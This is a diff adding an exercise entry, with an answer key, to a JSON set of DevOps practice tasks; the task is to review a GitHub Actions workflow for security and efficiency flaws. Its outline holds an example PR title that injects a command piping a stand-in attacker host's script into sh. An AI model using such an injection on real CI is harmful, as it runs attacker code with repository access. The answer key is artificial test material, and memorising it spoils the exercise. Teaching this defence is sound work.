@@ -4647,6 +4647,43 @@
     ]
   },
   {
+    "id": "ci-review-pr-workflow",
+    "category": "Cloud & DevOps",
+    "title": "Review a pull request workflow",
+    "difficulty": "Intermediate",
+    "minutes": 20,
+    "topic": "ci-cd",
+    "prompt": "A monorepo's `ci.yml` runs `on: [push, pull_request]` with no `permissions` or `concurrency` block. One job uses a matrix over `content-service` and `auth-service`. It runs `actions/setup-node@v7` with `cache: npm` but no `cache-dependency-path`, then `npm ci && npm test` in `services/<service>`. It ends with `run: echo \"Checking PR ${{ github.event.pull_request.title }}\"` and `uses: some-org/coverage-comment@main`. actionlint reports one problem. Review the whole workflow: list what is wrong, why it matters, and the fix.",
+    "constraints": [
+      "Pull requests from forks must be safe to run.",
+      "Each pull request should use as few runner minutes as it needs.",
+      "Keep the workflow's behaviour for pushes to `main`."
+    ],
+    "hints": [
+      "When does `${{ }}` get replaced, and what does the shell see after that?",
+      "What can a tag or a branch name of a third-party action point to tomorrow?"
+    ],
+    "criteria": [
+      "I found the script injection: the PR title is pasted into the script before the shell runs it, so a title can run commands. I passed it through `env:` and used `\"$PR_TITLE\"`.",
+      "I pinned the third-party action to a full commit SHA, with the version in a comment.",
+      "I set `permissions: contents: read` at the top, and granted more only to a job that needs it.",
+      "I added `concurrency` that cancels superseded pull request runs but not runs on `main`.",
+      "I pointed `cache-dependency-path` at each service's lock file, and limited `push` to `main` so a branch with a PR doesn't run twice.",
+      "I said that actionlint found only the injection, so the rest needed a human review."
+    ],
+    "outline": [
+      "Script injection: GitHub replaces `${{ github.event.pull_request.title }}` in the script text before the shell starts. A title such as `x\"; curl https://attacker.example | sh; echo \"` closes the quote and runs. actionlint 1.7 flags this (\"potentially untrusted ... pass it through an environment variable\"). Fix: `env: PR_TITLE: ${{ github.event.pull_request.title }}` and `run: echo \"Checking PR $PR_TITLE\"`; the shell then treats the title as data.",
+      "The same applies to every value a contributor controls: branch names, issue and comment bodies, commit messages.",
+      "`some-org/coverage-comment@main` runs whatever is on that branch on the next run. Pin third-party actions to a full commit SHA (`@<40-hex sha> # v2.3.1`) and let Dependabot propose updates.",
+      "Without a `permissions` block the `GITHUB_TOKEN` gets the repository's default, which may include write access. Declare `permissions: contents: read` at the workflow level, and add scopes per job only where needed.",
+      "`concurrency: group: ci-${{ github.workflow }}-${{ github.ref }}` with `cancel-in-progress: ${{ github.event_name == 'pull_request' }}` stops a new push to a PR from waiting behind the old run, without cancelling `main` builds.",
+      "`on: [push, pull_request]` runs twice for a branch that has a PR (once for the push, once for the PR). Use `push: branches: [main]` plus `pull_request`.",
+      "`setup-node` builds the npm cache key from a lock file it looks for at the repository root. In a monorepo set `cache-dependency-path: services/${{ matrix.service }}/package-lock.json`.",
+      "Fork pull requests with the `pull_request` event get a read-only token and no secrets. Don't switch to `pull_request_target` to get secrets for code you then check out and run from the fork.",
+      "Run actionlint in CI to catch injections and typos, and review the rest by hand: pinning, permissions, triggers and caching are not errors actionlint reports."
+    ]
+  },
+  {
     "id": "gitops-canary-analysis",
     "category": "Cloud & DevOps",
     "title": "Add an automated canary to GitOps",
